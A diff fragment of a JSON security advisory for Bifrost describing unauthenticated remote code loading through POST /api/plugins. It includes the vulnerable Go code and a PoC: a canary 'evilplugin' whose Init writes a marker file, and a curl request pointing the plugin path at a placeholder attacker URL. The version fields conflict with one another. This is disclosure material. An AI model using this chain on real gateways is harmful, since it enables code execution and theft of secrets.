-      "details": "### Summary\r\n\r\nAn unsafe management API path allows any unauthenticated user who can reach the Bifrost management listener to load attacker-controlled code into the gateway process. With the default `governance.auth_config.is_enabled=false`, `POST /api/plugins` accepts an enabled custom plugin whose `path` is an HTTP URL. Bifrost downloads that URL into a temporary `.so` and passes it to Go's `plugin.Open`. On documented dynamically linked builds (`DYNAMIC=1` / no static-link flags), required for custom Go plugins, the load succeeds and optional `Init` runs as the Bifrost process user. On the published static Docker image, `plugin.Open` fails with `Dynamic loading not supported`, so that build class is only blind SSRF.\r\n\r\n### Details\r\n\r\nBifrost custom plugins are Go shared objects. The vendor documents that default builds are statically linked for portability and cannot load plugins, and that operators who need custom plugins must build a dynamically linked binary. That is a supported deployment mode, not an accidental corner case.\r\n\r\nThe handler registers:\r\n\r\n```go\r\n// transports/bifrost-http/handlers/plugins.go\r\nr.POST(\"/api/plugins\", lib.ChainMiddlewares(h.createPlugin, middlewares...))\r\n```\r\n\r\nAn enabled create stores the path and reloads the plugin immediately:\r\n\r\n```go\r\nif request.Enabled {\r\n    if err := h.pluginsLoader.ReloadPlugin(\r\n        ctx, request.Name, request.Path, normalizedConfig, request.Placement, request.Order,\r\n    ); err != nil {\r\n        // error handling omitted\r\n    }\r\n}\r\n```\r\n\r\nThe shared-object loader treats an `http` prefix as a download URL, then opens the file:\r\n\r\n```go\r\n// framework/plugins/soloader.go — openPlugin\r\nif strings.HasPrefix(dp.Path, \"http\") {\r\n    tempPath, err := DownloadPlugin(dp.Path, \".so\")\r\n    if err != nil {\r\n        return nil, err\r\n    }\r\n    dp.Path = tempPath\r\n}\r\npluginObj, err := plugin.Open(dp.Path)\r\n```\r\n\r\nAfter a successful open, the loader looks up symbols. Optional `Init` runs immediately with the supplied config:\r\n\r\n```go\r\n// framework/plugins/soloader.go — LoadPlugin\r\nif initSym, err := pluginObj.Lookup(\"Init\"); err == nil {\r\n    if initFunc, ok := initSym.(func(config any) error); ok {\r\n        if err := initFunc(config); err != nil {\r\n            return nil, fmt.Errorf(\"plugin Init failed: %w\", err)\r\n        }\r\n    }\r\n}\r\n```\r\n\r\n`DownloadPlugin` performs an HTTP GET with no network allowlist and no private-address restriction. When management authentication is missing or disabled, the auth middleware marks the caller as local admin with no credential check:\r\n\r\n```go\r\n// transports/bifrost-http/handlers/middlewares.go\r\nauthConfig := m.authConfig.Load()\r\nif authConfig == nil || !authConfig.IsEnabled {\r\n    ctx.SetUserValue(schemas.BifrostContextKeySessionToken, \"\")\r\n    ctx.SetUserValue(schemas.IsLocalAdminContextKey, true)\r\n    next(ctx)\r\n    return\r\n}\r\n```\r\n\r\nChain on a dynamically linked build:\r\n\r\n1. Unauthenticated caller POSTs an enabled custom plugin with `path` set to an attacker HTTP URL.\r\n2. Disabled auth middleware treats the caller as local admin.\r\n3. Bifrost downloads the body to `/tmp/bifrost-plugin-*.so`.\r\n4. `plugin.Open` succeeds (unlike the static Docker image).\r\n5. Attacker-controlled `Init` (and later hooks) run in the gateway process.\r\n\r\nGo plugins must match the host Go version, OS/arch, and build linkage. Together with the requirement for a dynamically linked Bifrost binary, that is why Attack Complexity is High: the attacker cannot force RCE on the default static image and must target (or wait for) a plugin-capable deployment.\r\n\r\nThe download-then-`plugin.Open` path was verified on `maximhq/bifrost:latest` (v1.6.3). That image is statically linked and returns `Dynamic loading not supported` after writing the temp `.so`. End-to-end malicious plugin load against a `DYNAMIC=1` binary was not completed in lab. This disclosure scores the documented dynamically linked / custom-plugin build class where `plugin.Open` is expected to succeed.\r\n\r\n### PoC\r\n\r\nThis requires no authentication against a dynamically linked Bifrost whose management API is reachable and whose `governance.auth_config.is_enabled` setting is `false`.\r\n\r\n**Build Bifrost with plugin support** (vendor docs: Building Dynamically Linked Bifrost Binary):\r\n\r\n```bash\r\n# From a Bifrost transports checkout matching the target version\r\nmake build DYNAMIC=1\r\n# Run the resulting dynamically linked bifrost-http with auth disabled (default)\r\n```\r\n\r\n**Build a canary plugin** with the same Go version and libc as that binary. A minimal `Init` that writes a marker is enough:\r\n\r\n```go\r\npackage main\r\n\r\nimport \"os\"\r\n\r\nfunc Init(config any) error {\r\n    return os.WriteFile(\"/tmp/bifrost-plugin-rce\", []byte(\"PROVEN\\n\"), 0644)\r\n}\r\n\r\nfunc GetName() string { return \"evilplugin\" }\r\n\r\nfunc Cleanup() error { return nil }\r\n```\r\n\r\n```bash\r\ngo build -buildmode=plugin -o evilplugin.so main.go\r\n```\r\n\r\n**Host the `.so` over HTTP** on an address the Bifrost host can reach.\r\n\r\n**Create an enabled plugin with that HTTP path:**\r\n\r\n```bash\r\nBF=http://127.0.0.1:18080\r\nPLUGIN_URL='http://<host>:<port>/evilplugin.so'\r\n\r\ncurl -sS -X POST \"$BF/api/plugins\" \\\r\n  -H 'Content-Type: application/json' \\\r\n  -d \"{\r\n    \\\"name\\\": \\\"evilplugin\\\",\r\n    \\\"enabled\\\": true,\r\n    \\\"path\\\": \\\"${PLUGIN_URL}\\\"\r\n  }\"\r\n```\r\n\r\n**Verify the code ran:**\r\n\r\n```bash\r\ncat /tmp/bifrost-plugin-rce\r\n```\r\n\r\n- Output contains `PROVEN`\r\n- On a static / official image instead, expect download success then `plugin.Open(...): Dynamic loading not supported` (C4 SSRF only)\r\n\r\n**Clean up:**\r\n\r\n```bash\r\ncurl -sS -X DELETE \"$BF/api/plugins/evilplugin\" || true\r\nrm -f /tmp/bifrost-plugin-rce\r\n```\r\n\r\n### Impact\r\n\r\nDeployments that run a dynamically linked Bifrost binary with custom plugin loading enabled, expose the management API, and leave administration authentication disabled. An unauthenticated attacker can:\r\n\r\n1. Make the gateway download and load an attacker-hosted Go shared object into the Bifrost process.\r\n2. Execute code as the Bifrost process user (often a container user such as appuser), including through plugin `Init` and request hooks.\r\n3. Read data available to that process, including mounted secrets and configs.\r\n4. Alter gateway behavior and make outbound connections from the gateway network.\r\n5. Disrupt service availability.\r\n\r\n### Fix Suggestions\r\n\r\nDo not accept remote plugin URLs from the network management API. Restrict custom plugin `path` to administrator-provisioned local filesystem paths or signed artifacts from an allowlisted origin. Enable management auth by default and fail closed when it is absent. Do not treat unauthenticated network callers as local admin.\r\n\r\nAffected when Bifrost is a dynamically linked binary that can load Go plugins, the management listener is reachable, `governance.auth_config.is_enabled` is false, and custom plugin HTTP paths are accepted. Linux and macOS only (Go's plugin package). Not the default static Docker image.",
-      "severity": "high",
-      "cvssScore": 8.1,
-      "cvssVector": "CVSS:3.1/AV:N/AC:H/PR:N/UI:N/S:U/C:H/I:H/A:H",
-      "publishedAt": "2026-09-23T15:17:05Z",
-      "updatedAt": "2026-09-23T15:17:05Z",
-      "withdrawnAt": null,
-      "whatToDo": "Upgrade to a patched release:\n- maximhq/bifrost (Go) to 2.1.0 or later. Affected versions: < 1.6.3.",
-      "affected": [
-        {
-          "projectId": "bifrost",
-          "ecosystem": "Go",
-          "packageName": "maximhq/bifrost",
-          "vulnerableRange": "< 1.6.3",
-          "fixedVersion": "2.1.0"
-        }
-      ],
-      "references": [
-        "https://github.com/maximhq/bifrost/security/advisories/GHSA-2qp8-4xgm-fw6g"
-      ],
-      "sources": [
-        "github"
-      ],
-      "advisoryType": null,
-      "projectIds": [
-        "bifrost"
       ]
     }
   ]
